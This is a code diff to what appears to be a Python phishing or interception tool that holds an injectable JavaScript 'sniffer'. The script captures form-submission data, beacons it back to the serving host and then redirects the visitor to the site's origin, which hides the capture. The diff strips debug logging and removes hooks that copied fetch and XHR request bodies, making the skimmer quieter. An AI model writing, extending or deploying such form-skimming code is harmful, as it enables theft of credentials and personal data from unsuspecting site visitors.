@@ -19,7 +19,6 @@ server_started = False
 SNIFFER_JS = """
 (function() {
     function sendData(data) {
-        console.log("[SNIFFER] Sending:", data);
         navigator.sendBeacon('/', JSON.stringify(data));
     }
 
@@ -31,25 +30,6 @@ SNIFFER_JS = """
         sendData(data);
         setTimeout(() => { window.location.href = window.location.origin; }, 300);
     }, true);
-
-    const origFetch = window.fetch;
-    window.fetch = function(...args) {
-        const body = args[1]?.body;
-        if (body) {
-            sendData({ajax_data: body});
-        }
-        return origFetch.apply(this, args);
-    };
-
-    const origXHR = XMLHttpRequest.prototype.send;
-    XMLHttpRequest.prototype.send = function(body) {
-        if (body) {
-            sendData({xhr_data: body});
-        }
-        return origXHR.apply(this, arguments);
-    };
-
-    console.log("[SNIFFER] Installed");
 })();
 """
 
